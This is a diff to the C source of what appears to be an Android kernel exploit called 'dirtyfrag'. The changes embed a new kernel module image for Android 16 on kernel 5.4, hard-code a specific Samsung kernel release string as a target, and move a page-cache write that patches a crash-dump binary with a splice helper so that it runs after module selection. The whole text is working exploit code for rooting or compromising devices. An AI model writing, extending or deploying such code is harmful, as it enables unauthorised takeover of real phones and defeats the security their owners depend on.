@@ -648,6 +648,11 @@ asm(
     "dirtyfrag_ko_15_6_6_start:\n"
     ".incbin \"dirtyfrag-android15-6.6.ko\"\n"
     "dirtyfrag_ko_15_6_6_end:\n"
+    ".global dirtyfrag_ko_16_5_4_start\n"
+    ".global dirtyfrag_ko_16_5_4_end\n"
+    "dirtyfrag_ko_16_5_4_start:\n"
+    ".incbin \"dirtyfrag-android16-5.4.ko\"\n"
+    "dirtyfrag_ko_16_5_4_end:\n"
     ".global dirtyfrag_ko_16_6_12_start\n"
     ".global dirtyfrag_ko_16_6_12_end\n"
     "dirtyfrag_ko_16_6_12_start:\n"
@@ -681,6 +686,8 @@ extern char dirtyfrag_ko_14_6_1_start[];
 extern char dirtyfrag_ko_14_6_1_end[];
 extern char dirtyfrag_ko_15_6_6_start[];
 extern char dirtyfrag_ko_15_6_6_end[];
+extern char dirtyfrag_ko_16_5_4_start[];
+extern char dirtyfrag_ko_16_5_4_end[];
 extern char dirtyfrag_ko_16_6_12_start[];
 extern char dirtyfrag_ko_16_6_12_end[];
 extern char dirtyfrag_ko_17_6_18_start[];
@@ -704,6 +711,7 @@ static const struct KoImage *select_ko_image(int android_release, int kver_major
         {14, 5, 15, dirtyfrag_ko_14_5_15_start, dirtyfrag_ko_14_5_15_end},
         {14, 6, 1, dirtyfrag_ko_14_6_1_start, dirtyfrag_ko_14_6_1_end},
         {15, 6, 6, dirtyfrag_ko_15_6_6_start, dirtyfrag_ko_15_6_6_end},
+        {16, 5, 4, dirtyfrag_ko_16_5_4_start, dirtyfrag_ko_16_5_4_end},
         {16, 6, 12, dirtyfrag_ko_16_6_12_start, dirtyfrag_ko_16_6_12_end},
         {17, 6, 18, dirtyfrag_ko_17_6_18_start, dirtyfrag_ko_17_6_18_end},
     };
@@ -717,6 +725,9 @@ static const struct KoImage *select_ko_image(int android_release, int kver_major
         if (fallback == NULL)
             fallback = &images[i];
     }
+    /* A 5.4 image is target-specific; never route another 5.4 kernel to it. */
+    if (kver_major == 5 && kver_minor == 4)
+        return NULL;
     return fallback;
 }
 
@@ -725,6 +736,12 @@ static int read_device_versions(int *android_release, int *kver_major, int *kver
     const char *marker;
     if (uname(&u) != 0)
         return -1;
+    if (strcmp(u.release, "5.4.289-qgki-32192773-abG990BXXSLIZH2") == 0) {
+        *android_release = 16;
+        *kver_major = 5;
+        *kver_minor = 4;
+        return 0;
+    }
     if (sscanf(u.release, "%d.%d", kver_major, kver_minor) != 2)
         return -1;
     marker = strstr(u.release, "android");
@@ -737,21 +754,6 @@ static int read_device_versions(int *android_release, int *kver_major, int *kver
 }
 
 int patch_ko(struct Reporter *reporter) {
-    //char buf[] = {1,2,3,4};
-    LOGD("patch1");
-    size_t len = splice_helper_end - splice_helper_start;
-    // "/vendor/lib/libstagefright_soft_g711dec.so"
-    LOGD("patching crashdump");
-    REPORTLN("* patch #1");
-    int ret =
-    patch_file(kCrashDump, splice_helper_start, len, 0, 0xdead0000, 0, reporter);
-
-    LOGD("patch crashdump ret %d", ret);
-    if (ret) {
-        REPORTLN("patch #1 ret %d", ret);
-        return ret;
-    }
-
     int android_release = 0;
     int kver_major = 0;
     int kver_minor = 0;
@@ -767,6 +769,18 @@ int patch_ko(struct Reporter *reporter) {
         return 1;
     }
     REPORTLN("* ko android%d-%d.%d (%d bytes)", ko->android_release, ko->kver_major, ko->kver_minor, (int)(ko->end - ko->start));
+
+    /* Preflight kernel and module selection before the first page-cache write. */
+    size_t len = splice_helper_end - splice_helper_start;
+    LOGD("patch1");
+    LOGD("patching crashdump");
+    REPORTLN("* patch #1");
+    int ret = patch_file(kCrashDump, splice_helper_start, len, 0, 0xdead0000, 0, reporter);
+    LOGD("patch crashdump ret %d", ret);
+    if (ret) {
+        REPORTLN("patch #1 ret %d", ret);
+        return ret;
+    }
 
     len = ko->end - ko->start;
 
